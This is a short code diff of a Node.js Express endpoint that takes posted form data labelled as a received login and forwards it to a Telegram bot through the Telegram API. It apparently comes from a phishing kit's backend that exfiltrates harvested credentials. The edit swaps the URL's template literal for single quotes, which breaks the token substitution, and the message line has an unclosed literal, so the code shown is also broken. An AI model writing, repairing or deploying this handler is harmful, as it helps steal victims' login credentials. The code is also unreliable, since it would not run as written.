@@ -20,7 +20,7 @@ app.post('/api/formData', async (req, res) => {
 
     const text = `🛒 Newl login Received\n\nformData: ${payload};
 
-    const telegramUrl = `https://api.telegram.org/bot${process.env.TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const telegramUrl = 'https://api.telegram.org/bot${process.env.TELEGRAM_BOT_TOKEN}/sendMessage';
 
     const tgResponse = await fetch(telegramUrl, {
       method: 'POST',
